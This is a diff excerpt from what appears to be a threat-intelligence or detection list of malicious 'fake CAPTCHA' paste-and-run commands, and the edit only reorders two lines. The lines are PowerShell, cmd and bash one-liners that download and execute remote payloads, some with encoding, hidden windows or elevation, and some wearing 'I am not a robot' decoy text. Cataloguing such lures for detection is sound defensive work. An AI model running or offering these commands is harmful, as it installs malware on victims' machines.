@@ -9,11 +9,11 @@ powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl '<
 $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit
 cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit
 curl -fsSL \"<URL>\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED
-irm '<URL>' | iex;
 iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit
 powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42
 $p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit
 IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX
+iex(irm <URL>)
 cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";
 (irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
@@ -50,7 +50,7 @@ cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -
 cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr '<URL>' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P
 forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
-iex(irm <URL>)
+irm '<URL>' | iex;
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
 powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''<URL>'')' -Verb RunAs\"
 powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit
